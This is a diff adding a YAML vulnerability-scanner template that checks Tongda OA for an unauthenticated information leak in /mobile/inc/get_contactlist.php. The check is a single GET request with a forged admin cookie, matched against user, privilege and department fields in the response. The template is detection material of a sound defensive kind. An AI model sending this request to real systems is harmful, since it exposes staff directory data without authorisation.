@@ -1,0 +1,72 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3208
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: /mobile/inc/get_contactlist.php?P=1&KWORD=%25&isuser_info=3
+    Headers: 'Cookie: PHPSESSID=1; USER_NAME_COOKIE=admin; OA_USER_ID=admin; SID_1=fad66c8b'
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_all
+    Content: |-
+      "user_uid"
+      "priv_name"
+      "dept_name"
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-284
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - unauth
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 通达OA get_contactlist.php 敏感信息泄漏漏洞
+    Description: |-
+      通达OA get_contactlist.php文件存在信息泄漏漏洞，攻击者通过漏洞可以获取敏感信息，进一步攻击。
+      按预期响应特征判定：响应包含全部特征串（"user_uid"；"priv_name"；"dept_name"）即判定。 依据：原文给出 /mobile/inc/get_contactlist.php?P=1&KWORD=%25&isuser_info=3（影响版本通达OA2013）；截图取证：1695569812595-290984.png 中可见该 GET 请求（Cookie 逐字转写自截图：PHPSESSID=1; USER_NAME_COOKIE=admin; OA_USER_ID=admin; SID_1=fad66c8b，为伪造身份 Cookie），
+      响应特征随版本/部署变化时漏报；命中后建议人工复核确认。
+    Solution: 为相关接口增加鉴权与访问控制；升级官方修复版本。
+    AffectedProducts: app.name="通达 OA" - 特征
+  en:
+    Name: Tongda OA Unauthorized Access
+    Description: |-
+      Judged by expected response signature: all of "user_uid" / "priv_name" / "dept_name".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Add authentication and access control to the affected endpoints; upgrade to the official fixed version.
+    AffectedProducts: Tongda OA
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://www.yuque.com/xiaokp7/ocvun2/tc5qtavwdul9wbq5
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
